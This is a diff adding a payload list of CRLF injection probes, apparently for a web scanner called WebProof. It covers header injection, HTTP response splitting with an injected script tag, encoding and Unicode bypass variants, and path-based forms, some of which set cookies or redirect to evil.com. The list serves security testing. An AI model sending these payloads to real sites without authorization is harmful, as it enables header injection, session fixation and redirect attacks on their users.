@@ -1,0 +1,70 @@
+# CRLF Injection Detection Probes — WebProof
+# Sources: OWASP, PayloadsAllTheThings (MIT)
+
+# ===================================================================
+# 1. STANDARD CRLF — HEADER INJECTION
+# ===================================================================
+%0d%0aX-Injected:true
+%0aX-Injected:true
+%0dX-Injected:true
+%0d%0aInjected-Header:true
+%0d%0aSet-Cookie:crlftest=1
+%0d%0aLocation:http://evil.com
+%0d%0aX-Forwarded-For:127.0.0.1
+%0d%0aHost:evil.com
+%0d%0aX-Custom:injected
+%0d%0aAccess-Control-Allow-Origin:*
+
+# ===================================================================
+# 2. DOUBLE CRLF — HTTP RESPONSE SPLITTING
+# ===================================================================
+%0d%0a%0d%0a<html>injected</html>
+%0d%0a%0d%0a<script>alert(1)</script>
+%0d%0aContent-Length:0%0d%0a%0d%0aHTTP/1.1 200 OK%0d%0aContent-Type:text/html%0d%0a%0d%0a<html>split</html>
+%0d%0a%0d%0aHTTP/1.1 302 Found%0d%0aLocation:http://evil.com
+
+# ===================================================================
+# 3. ENCODING VARIANTS
+# ===================================================================
+%E5%98%8A%E5%98%8DX-Injected:true
+%E5%98%8A%E5%98%8DSet-Cookie:crlftest=1
+%0D%0AX-Injected:true
+%0A%0DX-Injected:true
+\r\nX-Injected:true
+\nX-Injected:true
+%5cr%5cnX-Injected:true
+\r\nSet-Cookie:crlf=1
+\nLocation:http://evil.com
+
+# ===================================================================
+# 4. DOUBLE / TRIPLE ENCODING
+# ===================================================================
+%250d%250aX-Injected:true
+%250aX-Injected:true
+%25%30%64%25%30%61X-Injected:true
+%250d%250aSet-Cookie:crlftest=1
+%25250d%25250aX-Injected:true
+
+# ===================================================================
+# 5. UNICODE NORMALIZATION
+# ===================================================================
+%c0%8d%c0%8aX-Injected:true
+%c4%8d%c4%8aX-Injected:true
+%e0%80%8d%e0%80%8aX-Injected:true
+%u000d%u000aX-Injected:true
+%u000aX-Injected:true
+
+# ===================================================================
+# 6. TAB/SPACE PREFIX
+# ===================================================================
+%09X-Injected:true
+%20%0d%0aX-Injected:true
+%09%0d%0aSet-Cookie:crlftest=1
+ %0d%0aX-Injected:true
+
+# ===================================================================
+# 7. PATH-BASED INJECTION
+# ===================================================================
+/%0d%0aX-Injected:true
+/page%0d%0aX-Injected:true%0d%0a
+/../%0d%0aX-Injected:true
